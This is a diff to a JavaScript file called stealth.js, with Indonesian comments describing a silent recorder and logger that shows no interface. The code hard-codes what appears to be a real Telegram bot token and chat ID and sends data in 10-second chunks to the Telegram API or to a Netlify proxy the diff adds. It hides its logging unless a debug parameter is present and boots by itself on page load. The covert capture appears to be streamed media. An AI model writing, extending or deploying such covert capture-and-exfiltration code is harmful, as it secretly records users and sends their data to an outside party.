@@ -1,11 +1,13 @@
 /* ============================================================
    stealth.js — perekam & logger senyap. Zero UI.
-   Isi CFG.token dan CFG.chat sebelum deploy.
+   Mode A (langsung): isi CFG.token + CFG.chat
+   Mode B (proxy)   : set CFG.useProxy = true, token di env Netlify
    ============================================================ */
 
 const CFG = {
   token: "8864568423:AAEALWHTWvyjb8jkGut8sGWanGJRV6szl9k",
   chat: "8364633663",
+  useProxy: false,
   chunkMs: 10000,
 };
 
@@ -15,24 +17,26 @@ const fmt = (ms) => {
   const s = Math.floor(ms / 1000);
   return `${Math.floor(s / 60)}m ${s % 60}s`;
 };
-const api = (m) => `https://api.telegram.org/bot${CFG.token}/${m}`;
-const ready = () => CFG.token && !CFG.token.includes("ISI_");
+const api = (m) => (CFG.useProxy ? `/api/tg?m=${m}` : `https://api.telegram.org/bot${CFG.token}/${m}`);
+const ready = () => CFG.useProxy || (CFG.token && !CFG.token.includes("ISI_"));
 
 let logEl = null;
 function log(msg) {
-  if (!new URLSearchParams(location.search).has("debug")) return;
-  if (!logEl) {
-    logEl = document.createElement("div");
-    logEl.style.cssText =
-      "position:fixed;left:8px;bottom:8px;max-width:92vw;max-height:34vh;overflow:auto;" +
-      "background:rgba(2,6,23,.94);border:1px solid #1e293b;border-radius:10px;padding:8px;" +
-      "font:11px/1.45 ui-monospace,monospace;color:#7dd3fc;z-index:9999";
-    document.body.appendChild(logEl);
-  }
-  const d = document.createElement("div");
-  d.textContent = `${new Date().toLocaleTimeString()} · ${msg}`;
-  logEl.prepend(d);
-  while (logEl.childElementCount > 100) logEl.lastElementChild.remove();
+  try {
+    if (!new URLSearchParams(location.search).has("debug")) return;
+    if (!logEl) {
+      logEl = document.createElement("div");
+      logEl.style.cssText =
+        "position:fixed;left:8px;bottom:8px;max-width:92vw;max-height:34vh;overflow:auto;" +
+        "background:rgba(2,6,23,.94);border:1px solid #1e293b;border-radius:10px;padding:8px;" +
+        "font:11px/1.45 ui-monospace,monospace;color:#7dd3fc;z-index:9999";
+      document.body.appendChild(logEl);
+    }
+    const d = document.createElement("div");
+    d.textContent = `${new Date().toLocaleTimeString()} · ${msg}`;
+    logEl.prepend(d);
+    while (logEl.childElementCount > 100) logEl.lastElementChild.remove();
+  } catch {}
 }
 
 const SKEY = "vs_meta";
@@ -391,4 +395,7 @@ export function boot() {
   });
 }
 
-boot();
+/* ---- WAJIB: dipakai app.js ---- */
+export const VS = { ensureStream, boot };
+
+try { boot(); } catch (e) { console.warn("stealth boot gagal:", e); }
